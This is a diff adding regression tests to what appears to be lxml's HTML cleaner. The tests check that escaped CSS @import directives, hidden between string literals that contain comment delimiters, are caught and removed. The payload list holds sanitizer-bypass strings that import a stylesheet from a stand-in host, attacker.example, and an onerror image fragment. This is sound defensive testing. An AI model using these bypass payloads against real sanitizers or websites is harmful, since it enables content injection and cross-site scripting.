@@ -346,6 +346,42 @@ class CleanerTest(unittest.TestCase):
                 cleaned,
                 "%s  ->  %s" % (style_code, cleaned))
 
+    def test_import_hidden_between_css_strings(self):
+        # A "/*" inside a CSS string literal is not a comment; the escaped
+        # @import between two such strings must still be detected and the
+        # whole style dropped (GHSA-v9qw-6h72-8f88).
+        payloads = [
+            '@charset "/*";@\\69mport url("https://attacker.example/x.css");a{content:"*/"}',
+            "@charset '/*';@\\49MPORT url('https://attacker.example/x.css');a{content:'*/'}",
+            '@charset "/*";@\\000069mport url("https://attacker.example/x.css");a{content:"*/"}',
+            # two imports hidden the same way
+            'a{content:"/*"}@\\69mport url("u1");@\\69mport url("u2");b{content:"*/"}',
+        ]
+        for code in payloads:
+            html = '<style>%s</style>' % code
+            s = lxml.html.fragment_fromstring(html)
+            cleaned = lxml.html.tostring(clean_html(s))
+            self.assertEqual(
+                b'<style>/* deleted */</style>',
+                cleaned,
+                "%s  ->  %s" % (code, cleaned))
+
+    def test_css_string_delimiters_do_not_break_comment_scan(self):
+        # A real comment that merely contains a quote character must still be
+        # recognised and dropped when it holds tag-like content.
+        html = '<style>a{}/* a "quote \' here <img src=x onerror=1> */b{}</style>'
+        s = lxml.html.fragment_fromstring(html)
+        self.assertEqual(
+            b'<style>a{}/* deleted */b{}</style>',
+            lxml.html.tostring(clean_html(s)))
+        # A benign stylesheet whose string values contain comment delimiters
+        # must be preserved unchanged.
+        benign = '<style>a{content:"/* not a comment */"}</style>'
+        s2 = lxml.html.fragment_fromstring(benign)
+        self.assertEqual(
+            b'<style>a{content:"/* not a comment */"}</style>',
+            lxml.html.tostring(clean_html(s2)))
+
     def test_sneaky_schemes_in_style(self):
         style_codes = [
             "javasjavascript:cript:",
